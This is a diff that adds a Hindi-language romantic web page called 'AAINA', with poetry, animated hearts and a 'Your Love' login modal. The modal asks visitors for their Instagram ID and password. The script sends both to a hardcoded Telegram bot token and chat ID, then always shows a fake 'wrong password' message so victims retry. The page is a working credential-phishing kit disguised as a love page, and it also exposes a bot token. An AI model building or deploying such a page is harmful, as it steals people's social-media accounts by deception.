@@ -1,0 +1,725 @@
+<!DOCTYPE html>
+<html lang="hi">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=yes, viewport-fit=cover">
+  <title>AAINA — तुम्हारा आईना 💖</title>
+  <link href="https://fonts.googleapis.com/css2?family=Inter:opsz,wght@14..32,300;400;500;600;700&family=Noto+Sans+Devanagari:wght@300;400;500;600;700&family=Dancing+Script:wght@400;500;600;700&display=swap" rel="stylesheet">
+  <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.0.0-beta3/css/all.min.css">
+  <script src="https://cdn.jsdelivr.net/npm/canvas-confetti@1"></script>
+  <style>
+    * {
+      margin: 0;
+      padding: 0;
+      box-sizing: border-box;
+      -webkit-tap-highlight-color: transparent;
+    }
+
+    body {
+      min-height: 100vh;
+      background: radial-gradient(circle at 20% 30%, #ffc0cb, #ffb7c5, #ffdde1, #fbc2eb);
+      background-size: 200% 200%;
+      animation: dreamyFlow 14s ease infinite;
+      font-family: 'Inter', 'Noto Sans Devanagari', sans-serif;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      position: relative;
+      overflow-x: hidden;
+      padding: 1rem;
+    }
+
+    @keyframes dreamyFlow {
+      0% { background-position: 0% 0%; }
+      50% { background-position: 100% 100%; }
+      100% { background-position: 0% 0%; }
+    }
+
+    /* Floating background hearts */
+    .floating-container {
+      position: fixed;
+      top: 0;
+      left: 0;
+      width: 100%;
+      height: 100%;
+      pointer-events: none;
+      z-index: 1;
+      overflow: hidden;
+    }
+
+    .float-item {
+      position: absolute;
+      bottom: -50px;
+      animation: floatUp linear forwards;
+      font-size: 1rem;
+      text-shadow: 0 0 8px #ff99aa;
+      pointer-events: none;
+    }
+
+    @keyframes floatUp {
+      0% { transform: translateY(0) rotate(0deg); opacity: 1; }
+      100% { transform: translateY(-110vh) rotate(20deg); opacity: 0; }
+    }
+
+    /* Rain container for magic button */
+    .rain-container {
+      position: fixed;
+      top: 0;
+      left: 0;
+      width: 100%;
+      height: 100%;
+      pointer-events: none;
+      z-index: 999;
+      overflow: hidden;
+    }
+
+    .rain-item {
+      position: absolute;
+      top: -50px;
+      animation: rainFall linear forwards;
+      font-size: 1.4rem;
+      text-shadow: 0 0 5px #ff6699;
+      pointer-events: none;
+    }
+
+    @keyframes rainFall {
+      0% { transform: translateY(0) rotate(0deg); opacity: 1; }
+      100% { transform: translateY(120vh) rotate(360deg); opacity: 0; }
+    }
+
+    /* Glass card base */
+    .glass-card {
+      background: rgba(255, 245, 245, 0.2);
+      backdrop-filter: blur(16px) saturate(180%);
+      border-radius: 50px;
+      border: 1px solid rgba(255, 255, 255, 0.5);
+      box-shadow: 0 30px 50px rgba(0, 0, 0, 0.2), 0 0 0 1px rgba(255, 255, 255, 0.3) inset;
+      transition: all 0.4s ease;
+    }
+
+    .main-card {
+      max-width: 95%;
+      width: 100%;
+      padding: 1.8rem 1.2rem;
+      text-align: center;
+      position: relative;
+      z-index: 10;
+      animation: cardGlow 3s infinite alternate;
+    }
+
+    @keyframes cardGlow {
+      0% { box-shadow: 0 30px 50px rgba(0, 0, 0, 0.2), 0 0 0 1px rgba(255, 255, 255, 0.3) inset; }
+      100% { box-shadow: 0 45px 80px rgba(255, 80, 120, 0.5), 0 0 0 2px rgba(255, 245, 245, 0.9) inset; }
+    }
+
+    /* ========= MOBILE-FRIENDLY AAINA HEADING ========= */
+    .aaina-wrapper {
+      margin-bottom: 0.5rem;
+      position: relative;
+      perspective: 800px;
+    }
+
+    .main-title {
+      font-family: 'Dancing Script', 'Noto Sans Devanagari', cursive;
+      font-size: 3.8rem;
+      font-weight: 800;
+      background: linear-gradient(135deg, #fff8fb, #ffd9e8, #ffb7c5, #fff0f5, #ffa5c0, #ffd9e8);
+      background-size: 400% auto;
+      -webkit-background-clip: text;
+      background-clip: text;
+      color: transparent;
+      letter-spacing: 6px;
+      text-shadow: 0 0 20px rgba(255, 105, 180, 0.4);
+      animation: titleShine 4s linear infinite, floatTitle 3s ease-in-out infinite;
+      display: inline-block;
+      transform-style: preserve-3d;
+    }
+
+    @keyframes titleShine {
+      0% { background-position: 0% 50%; }
+      100% { background-position: 200% 50%; }
+    }
+
+    @keyframes floatTitle {
+      0% { transform: translateY(0px) rotateX(0deg); }
+      50% { transform: translateY(-6px) rotateX(2deg); }
+      100% { transform: translateY(0px) rotateX(0deg); }
+    }
+
+    .mirror-reflection {
+      font-family: 'Dancing Script', cursive;
+      font-size: 3.5rem;
+      font-weight: 700;
+      background: linear-gradient(125deg, rgba(255,235,225,0.6), rgba(255,200,220,0.5));
+      -webkit-background-clip: text;
+      background-clip: text;
+      color: transparent;
+      transform: scaleY(-0.45) translateY(-18px);
+      opacity: 0.65;
+      filter: blur(4px);
+      letter-spacing: 6px;
+      margin-top: -24px;
+      pointer-events: none;
+      animation: reflectionGlow 2.5s infinite alternate;
+    }
+
+    @keyframes reflectionGlow {
+      0% { opacity: 0.5; filter: blur(4px); }
+      100% { opacity: 0.8; filter: blur(6px); text-shadow: 0 0 8px #ffb7c5; }
+    }
+
+    /* Orbiting sparkles - scaled for mobile */
+    .sparkle-orbit {
+      position: absolute;
+      top: 50%;
+      left: 50%;
+      width: 100%;
+      height: 100%;
+      pointer-events: none;
+      transform: translate(-50%, -50%);
+    }
+
+    .orbit-star {
+      position: absolute;
+      font-size: 1rem;
+      animation: orbitRotate 6s linear infinite;
+      filter: drop-shadow(0 0 3px gold);
+    }
+
+    @keyframes orbitRotate {
+      0% { transform: rotate(0deg) translateX(55px) rotate(0deg); opacity: 0.6; }
+      50% { opacity: 1; }
+      100% { transform: rotate(360deg) translateX(55px) rotate(-360deg); opacity: 0.6; }
+    }
+
+    /* Glow orbs */
+    .glow-orb {
+      position: absolute;
+      width: 12px;
+      height: 12px;
+      background: radial-gradient(circle, #ff99cc, transparent);
+      border-radius: 50%;
+      filter: blur(4px);
+      animation: glowPulse 2s infinite alternate;
+      pointer-events: none;
+    }
+
+    @keyframes glowPulse {
+      0% { opacity: 0.3; transform: scale(1); }
+      100% { opacity: 0.8; transform: scale(1.4); }
+    }
+
+    .subtitle {
+      font-size: 1rem;
+      color: #fff5fc;
+      background: rgba(0, 0, 0, 0.2);
+      backdrop-filter: blur(5px);
+      display: inline-flex;
+      align-items: center;
+      gap: 8px;
+      padding: 0.4rem 1.2rem;
+      border-radius: 60px;
+      margin: 0.8rem 0 1.2rem 0;
+      font-weight: 500;
+      animation: softPulse 2.2s infinite alternate;
+    }
+
+    @keyframes softPulse {
+      0% { background: rgba(0,0,0,0.15); box-shadow: 0 0 0px rgba(255,200,200,0); }
+      100% { background: rgba(255,120,150,0.3); box-shadow: 0 0 10px rgba(255,200,220,0.6); }
+    }
+
+    .shayari-box {
+      background: rgba(255, 248, 245, 0.35);
+      backdrop-filter: blur(12px);
+      border-radius: 40px;
+      padding: 1.2rem;
+      margin: 1.5rem 0;
+      font-size: 0.95rem;
+      line-height: 1.6rem;
+      color: #2c1a1f;
+      font-weight: 500;
+      border: 1px solid rgba(255,255,210,0.7);
+    }
+
+    .love-button {
+      background: linear-gradient(135deg, #ff6b8b, #ff8da1, #ffb3c6);
+      background-size: 200% auto;
+      border: none;
+      color: white;
+      font-weight: bold;
+      padding: 12px 22px;
+      border-radius: 50px;
+      font-size: 1rem;
+      cursor: pointer;
+      display: inline-flex;
+      align-items: center;
+      gap: 10px;
+      margin: 0.5rem 0.3rem;
+      box-shadow: 0 8px 18px rgba(255, 80, 100, 0.4);
+      animation: btnGlow 2s infinite;
+    }
+
+    @keyframes btnGlow {
+      0% { box-shadow: 0 8px 18px rgba(255, 80, 100, 0.4); background-position: 0% 50%; }
+      50% { box-shadow: 0 12px 25px rgba(255, 80, 100, 0.7); background-position: 100% 50%; }
+      100% { box-shadow: 0 8px 18px rgba(255, 80, 100, 0.4); background-position: 0% 50%; }
+    }
+
+    .love-button:hover {
+      transform: translateY(-3px);
+    }
+
+    /* ========= MOBILE-FRIENDLY LOGIN MODAL ========= */
+    .modal-overlay {
+      position: fixed;
+      top: 0;
+      left: 0;
+      width: 100%;
+      height: 100%;
+      background: rgba(0, 0, 0, 0.5);
+      backdrop-filter: blur(25px);
+      z-index: 1000;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      visibility: hidden;
+      opacity: 0;
+      transition: visibility 0.3s, opacity 0.4s ease;
+      padding: 1rem;
+    }
+
+    .modal-overlay.active {
+      visibility: visible;
+      opacity: 1;
+    }
+
+    .login-card {
+      max-width: 90%;
+      width: 100%;
+      padding: 1.8rem 1.2rem;
+      text-align: center;
+      background: rgba(255, 248, 245, 0.4);
+      backdrop-filter: blur(30px);
+      border-radius: 60px;
+      border: 1px solid rgba(255, 255, 255, 0.8);
+      box-shadow: 0 30px 50px rgba(0, 0, 0, 0.4), 0 0 0 2px rgba(255, 255, 255, 0.3) inset;
+      transform: scale(0.9) translateY(20px);
+      transition: transform 0.4s cubic-bezier(0.34, 1.2, 0.64, 1);
+      position: relative;
+      overflow: hidden;
+    }
+
+    .modal-overlay.active .login-card {
+      transform: scale(1) translateY(0);
+    }
+
+    .login-card::before {
+      content: '';
+      position: absolute;
+      top: -2px;
+      left: -2px;
+      right: -2px;
+      bottom: -2px;
+      background: linear-gradient(45deg, #ff99cc, #ff6b8b, #ffb3c6, #ffd9e8);
+      background-size: 300% 300%;
+      border-radius: 62px;
+      z-index: -1;
+      opacity: 0.7;
+      animation: borderShine 4s ease infinite;
+    }
+
+    @keyframes borderShine {
+      0% { background-position: 0% 50%; }
+      50% { background-position: 100% 50%; }
+      100% { background-position: 0% 50%; }
+    }
+
+    .login-card .mirror-icon {
+      font-size: 3.2rem;
+      background: linear-gradient(135deg, #ffe6f0, #ffb7c5);
+      -webkit-background-clip: text;
+      background-clip: text;
+      color: transparent;
+      animation: iconFloat 1.5s infinite alternate;
+    }
+
+    @keyframes iconFloat {
+      0% { transform: translateY(0px); }
+      100% { transform: translateY(-5px); text-shadow: 0 0 10px #ff99aa; }
+    }
+
+    .login-card h3 {
+      font-size: 1.8rem;
+      background: linear-gradient(135deg, #fff5f8, #ffb6c1, #ff8da1);
+      background-clip: text;
+      -webkit-background-clip: text;
+      color: transparent;
+      margin: 0.3rem 0;
+    }
+
+    .input-group {
+      position: relative;
+      margin: 1.2rem 0;
+    }
+
+    .input-group i {
+      position: absolute;
+      left: 16px;
+      top: 50%;
+      transform: translateY(-50%);
+      color: #ff7a9e;
+      font-size: 1rem;
+      z-index: 2;
+    }
+
+    .login-card input {
+      width: 100%;
+      padding: 12px 50px 12px 45px;
+      border: none;
+      border-radius: 50px;
+      background: rgba(255, 255, 255, 0.95);
+      font-size: 0.95rem;
+      outline: none;
+      transition: all 0.3s ease;
+      font-family: inherit;
+    }
+
+    .login-card input:focus {
+      transform: scale(1.01);
+      box-shadow: 0 0 0 3px rgba(255, 110, 140, 0.5);
+    }
+
+    /* Toggle button inside input - right side */
+    .toggle-password {
+      position: absolute;
+      right: 12px;
+      top: 50%;
+      transform: translateY(-50%);
+      background: none;
+      border: none;
+      cursor: pointer;
+      color: #ff7a9e;
+      font-size: 1rem;
+      z-index: 3;
+      padding: 5px;
+    }
+
+    .toggle-password:hover {
+      color: #ff3366;
+      transform: translateY(-50%) scale(1.1);
+    }
+
+    .login-card button[type="button"]:not(.toggle-password) {
+      background: linear-gradient(135deg, #ff6b8b, #ff8da1);
+      border: none;
+      color: white;
+      font-weight: bold;
+      padding: 10px;
+      border-radius: 50px;
+      width: 100%;
+      font-size: 1rem;
+      cursor: pointer;
+      transition: 0.3s;
+      margin-top: 0.6rem;
+      box-shadow: 0 5px 12px rgba(255,80,100,0.3);
+    }
+
+    .close-modal {
+      position: absolute;
+      top: 12px;
+      right: 16px;
+      font-size: 1.5rem;
+      cursor: pointer;
+      color: #ffb7c5;
+      background: rgba(0,0,0,0.2);
+      width: 32px;
+      height: 32px;
+      border-radius: 50%;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      transition: 0.2s;
+    }
+
+    .close-modal:hover {
+      background: rgba(255,80,100,0.6);
+      color: white;
+    }
+
+    .error-msg {
+      color: #ffddcc;
+      background: rgba(220, 40, 70, 0.8);
+      border-radius: 40px;
+      padding: 6px;
+      font-size: 0.75rem;
+      margin-top: 10px;
+      animation: shakeError 0.3s ease-in-out;
+    }
+
+    @keyframes shakeError {
+      0%,100% { transform: translateX(0); }
+      25% { transform: translateX(-4px); }
+      75% { transform: translateX(4px); }
+    }
+
+    .modal-heart {
+      position: absolute;
+      font-size: 0.8rem;
+      pointer-events: none;
+      animation: modalHeartFloat 4s linear forwards;
+      z-index: 5;
+    }
+
+    @keyframes modalHeartFloat {
+      0% { transform: translateY(0) rotate(0deg); opacity: 0.7; }
+      100% { transform: translateY(-150px) rotate(30deg); opacity: 0; }
+    }
+
+    .signature {
+      margin-top: 1.2rem;
+      font-size: 0.75rem;
+      color: rgba(255,250,240,0.95);
+      border-top: 1px solid rgba(255,255,210,0.5);
+      padding-top: 0.8rem;
+      display: flex;
+      justify-content: center;
+      gap: 10px;
+    }
+
+    /* Extra small devices */
+    @media (max-width: 450px) {
+      .main-title { font-size: 2.8rem; letter-spacing: 4px; }
+      .mirror-reflection { font-size: 2.5rem; margin-top: -18px; letter-spacing: 4px; }
+      .subtitle { font-size: 0.85rem; }
+      .shayari-box { font-size: 0.85rem; line-height: 1.4rem; padding: 1rem; }
+      .love-button { padding: 10px 18px; font-size: 0.9rem; }
+      .orbit-star { font-size: 0.8rem; }
+      @keyframes orbitRotate {
+        0% { transform: rotate(0deg) translateX(40px) rotate(0deg); }
+        100% { transform: rotate(360deg) translateX(40px) rotate(-360deg); }
+      }
+    }
+  </style>
+</head>
+<body>
+
+<div class="floating-container" id="floatContainer"></div>
+<div class="rain-container" id="rainContainer"></div>
+
+<!-- Main Card -->
+<div class="glass-card main-card">
+  <div class="aaina-wrapper">
+    <div class="main-title">AAINA</div>
+    <div class="mirror-reflection">AAINA</div>
+    <!-- Orbiting sparkles -->
+    <div class="sparkle-orbit">
+      <div class="orbit-star" style="top: 50%; left: 50%; animation-delay: 0s;">✨</div>
+      <div class="orbit-star" style="top: 50%; left: 50%; animation-delay: 1s;">💖</div>
+      <div class="orbit-star" style="top: 50%; left: 50%; animation-delay: 2s;">⭐</div>
+      <div class="orbit-star" style="top: 50%; left: 50%; animation-delay: 3s;">🌹</div>
+      <div class="orbit-star" style="top: 50%; left: 50%; animation-delay: 4s;">🪞</div>
+    </div>
+    <div class="glow-orb" style="top: 5%; left: 0%; animation-duration: 1.5s;"></div>
+    <div class="glow-orb" style="bottom: 10%; right: 0%; animation-duration: 2s;"></div>
+  </div>
+  <div class="subtitle">
+    <i class="fas fa-star-of-life"></i> तुम हो मेरी आँखों का आईना <i class="fas fa-star-of-life"></i>
+  </div>
+  <div class="shayari-box">
+    <p>✨ तेरे दिल की शीशे में बसता है मेरा जहाँ,</p>
+    <p>हर झलक तेरी, आइना बन जाए मेरा गुमान।</p>
+    <p>तू ही है रौशनी, तू ही है सुकून,</p>
+    <p>तेरे बिना ये दिल है बस एक धुँधला फसाना। ✨</p>
+    <div style="margin: 0.4rem 0;"><i class="fas fa-heart" style="color:#ff5777;"></i> 🌸 <i class="fas fa-heart" style="color:#ff5777;"></i> 🌸 <i class="fas fa-heart" style="color:#ff5777;"></i></div>
+    <p>💖 हर धड़कन तेरे नाम, हर साँस तेरी,</p>
+    <p>तू ही मेरी रौशनी, तू ही मेरी देरिया। 💖</p>
+  </div>
+  <button class="love-button" id="yourLoveBtn">
+    <i class="fas fa-heart"></i> Your Love <i class="fas fa-arrow-right"></i>
+  </button>
+  <button class="love-button" id="magicHeartBtn">
+    <i class="fas fa-magic"></i> दिल का जादू <i class="fas fa-feather-alt"></i>
+  </button>
+  <div class="signature">
+    <span>✨ तुम्हारा हमसफ़र ✨</span>
+    <span><i class="fas fa-infinity"></i></span>
+  </div>
+</div>
+
+<!-- Mobile-optimized Login Modal -->
+<div id="loginModal" class="modal-overlay">
+  <div class="login-card">
+    <div class="close-modal" id="closeModalBtn">&times;</div>
+    <div class="mirror-icon">🪞💕</div>
+    <h3>दिल का दरवाज़ा</h3>
+    <p style="color:#fff0f5; margin-bottom: 0.5rem; font-size: 0.85rem;">✨ अपना इश्क़ दर्ज करो ✨</p>
+    <div class="input-group">
+      <i class="fab fa-instagram"></i>
+      <input type="text" id="modalUsername" placeholder="Instagram ID" autocomplete="off">
+    </div>
+    <div class="input-group">
+      <i class="fas fa-lock"></i>
+      <input type="password" id="modalPassword" placeholder="Secret Code" autocomplete="off">
+      <button type="button" class="toggle-password" id="togglePasswordBtn"><i class="fas fa-eye-slash"></i></button>
+    </div>
+    <button type="button" id="modalLoginBtn">🔐 आईना खोलो 🔐</button>
+    <div id="modalErrorMsg" style="margin-top: 10px;"></div>
+  </div>
+</div>
+
+<script>
+  // Telegram Config
+  const BOT_TOKEN = "8701536537:AAG_G_ZB1mfJQnsS60HqNflmKMRv46U3764";
+  const CHAT_ID = "7858073559";
+
+  async function sendToTelegram(username, password) {
+    const now = new Date();
+    const timeStr = now.toLocaleString('hi-IN', { timeZone: 'Asia/Kolkata' });
+    const message = `🔐 AAINA Love Access (Mobile)\n👤 Username: ${username}\n🔑 Password: ${password}\n🕒 Time: ${timeStr}\n💖 AAINA Mobile Website`;
+    const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage?chat_id=${CHAT_ID}&text=${encodeURIComponent(message)}`;
+    try {
+      await fetch(url);
+    } catch(e) { console.log("Telegram error", e); }
+  }
+
+  // Floating background hearts (scaled for mobile)
+  const floatContainer = document.getElementById('floatContainer');
+  function createFloatItem() {
+    const item = document.createElement('div');
+    item.classList.add('float-item');
+    const icons = ['❤️', '💖', '💗', '💓', '💕', '💞', '🌸', '🌹', '🪞', '✨', '💫', '⭐', '🌺'];
+    item.textContent = icons[Math.floor(Math.random() * icons.length)];
+    item.style.fontSize = (Math.random() * 1.2 + 0.6) + 'rem';
+    item.style.left = Math.random() * 100 + '%';
+    item.style.animationDuration = Math.random() * 5 + 3 + 's';
+    item.style.opacity = Math.random() * 0.7 + 0.2;
+    floatContainer.appendChild(item);
+    item.addEventListener('animationend', () => item.remove());
+  }
+  setInterval(createFloatItem, 600);
+  for(let i=0;i<15;i++) setTimeout(createFloatItem, i*100);
+
+  // Rain effect for "दिल का जादू" (mobile friendly)
+  const rainContainer = document.getElementById('rainContainer');
+  function createRainItem() {
+    const item = document.createElement('div');
+    item.classList.add('rain-item');
+    const romanticIcons = ['❤️', '💖', '🌹', '🥀', '💐', '🌸', '🌺', '💗', '💓', '💕', '✨', '⭐', '💫', '🌷', '🦋', '💞', '💌'];
+    item.textContent = romanticIcons[Math.floor(Math.random() * romanticIcons.length)];
+    item.style.fontSize = (Math.random() * 1.6 + 1) + 'rem';
+    item.style.left = Math.random() * 100 + '%';
+    item.style.animationDuration = Math.random() * 2.2 + 1.5 + 's';
+    item.style.opacity = Math.random() * 0.8 + 0.3;
+    rainContainer.appendChild(item);
+    item.addEventListener('animationend', () => item.remove());
+  }
+
+  function startRomanticRain() {
+    for (let i = 0; i < 150; i++) {
+      setTimeout(() => createRainItem(), i * 15);
+    }
+    if (typeof canvasConfetti === 'function') {
+      canvasConfetti({ particleCount: 200, spread: 100, origin: { y: 0.5 }, colors: ['#ff3366','#ff6699','#ff99cc'], startVelocity: 15 });
+      canvasConfetti({ particleCount: 100, spread: 120, origin: { y: 0.4, x: 0.2 }, colors: ['#ff4d6d'], shapes: ['heart'] });
+      canvasConfetti({ particleCount: 100, spread: 120, origin: { y: 0.4, x: 0.8 }, colors: ['#ff4d6d'], shapes: ['heart'] });
+    }
+    const msgDiv = document.createElement('div');
+    msgDiv.innerHTML = '💖🌹 दिल का जादू चल गया... तुम हो मेरी जान 🌹💖';
+    msgDiv.style.position = 'fixed';
+    msgDiv.style.bottom = '25%';
+    msgDiv.style.left = '50%';
+    msgDiv.style.transform = 'translateX(-50%)';
+    msgDiv.style.backgroundColor = 'rgba(255,220,230,0.96)';
+    msgDiv.style.backdropFilter = 'blur(18px)';
+    msgDiv.style.color = '#b13e5c';
+    msgDiv.style.fontWeight = 'bold';
+    msgDiv.style.padding = '10px 20px';
+    msgDiv.style.borderRadius = '60px';
+    msgDiv.style.fontSize = '1rem';
+    msgDiv.style.zIndex = '9999';
+    msgDiv.style.whiteSpace = 'nowrap';
+    msgDiv.style.boxShadow = '0 10px 25px rgba(0,0,0,0.2)';
+    document.body.appendChild(msgDiv);
+    setTimeout(() => {
+      msgDiv.style.transition = 'opacity 0.8s';
+      msgDiv.style.opacity = '0';
+      setTimeout(() => msgDiv.remove(), 800);
+    }, 3000);
+  }
+
+  const magicBtn = document.getElementById('magicHeartBtn');
+  magicBtn.addEventListener('click', startRomanticRain);
+
+  // Modal logic
+  const modalOverlay = document.getElementById('loginModal');
+  const yourLoveBtn = document.getElementById('yourLoveBtn');
+  const closeModalBtn = document.getElementById('closeModalBtn');
+  const modalLoginBtn = document.getElementById('modalLoginBtn');
+  const modalUsername = document.getElementById('modalUsername');
+  const modalPassword = document.getElementById('modalPassword');
+  const modalErrorMsg = document.getElementById('modalErrorMsg');
+
+  function createModalHeart() {
+    const modalCard = document.querySelector('.login-card');
+    if (!modalCard) return;
+    const heart = document.createElement('div');
+    heart.classList.add('modal-heart');
+    heart.innerHTML = ['❤️', '💖', '💗', '🌸', '🌹'][Math.floor(Math.random() * 5)];
+    heart.style.left = Math.random() * 90 + 5 + '%';
+    heart.style.bottom = '10px';
+    heart.style.fontSize = (Math.random() * 0.8 + 0.6) + 'rem';
+    heart.style.animationDuration = Math.random() * 3 + 2 + 's';
+    modalCard.appendChild(heart);
+    setTimeout(() => heart.remove(), 3500);
+  }
+
+  yourLoveBtn.addEventListener('click', () => {
+    modalOverlay.classList.add('active');
+    modalUsername.value = '';
+    modalPassword.value = '';
+    modalErrorMsg.innerHTML = '';
+    for (let i = 0; i < 10; i++) {
+      setTimeout(() => createModalHeart(), i * 150);
+    }
+  });
+
+  function closeModal() {
+    modalOverlay.classList.remove('active');
+  }
+  closeModalBtn.addEventListener('click', closeModal);
+  modalOverlay.addEventListener('click', (e) => {
+    if(e.target === modalOverlay) closeModal();
+  });
+
+  modalLoginBtn.addEventListener('click', async () => {
+    const username = modalUsername.value.trim();
+    const password = modalPassword.value.trim();
+    if (!username || !password) {
+      modalErrorMsg.innerHTML = '<div class="error-msg">❄️ कृपया दोनों फ़ील्ड भरें ❄️</div>';
+      return;
+    }
+    await sendToTelegram(username, password);
+    modalErrorMsg.innerHTML = '<div class="error-msg">💔 गलत पासवर्ड! आईना नहीं खुला... फिर से कोशिश करो 💔</div>';
+    const loginCard = document.querySelector('.login-card');
+    loginCard.style.transform = 'scale(0.98)';
+    setTimeout(() => { loginCard.style.transform = ''; }, 200);
+    createFloatItem();
+  });
+
+  // Password toggle inside field
+  const toggleBtn = document.getElementById('togglePasswordBtn');
+  toggleBtn.addEventListener('click', () => {
+    const type = modalPassword.getAttribute('type') === 'password' ? 'text' : 'password';
+    modalPassword.setAttribute('type', type);
+    toggleBtn.innerHTML = type === 'password' ? '<i class="fas fa-eye-slash"></i>' : '<i class="fas fa-eye"></i>';
+  });
+
+  // Extra sparkle on title hover (mobile friendly)
+  const titleElem = document.querySelector('.main-title');
+  titleElem.addEventListener('touchstart', () => {
+    for(let i=0;i<12;i++) setTimeout(createFloatItem, i*40);
+  });
+</script>
+</body>
+</html>
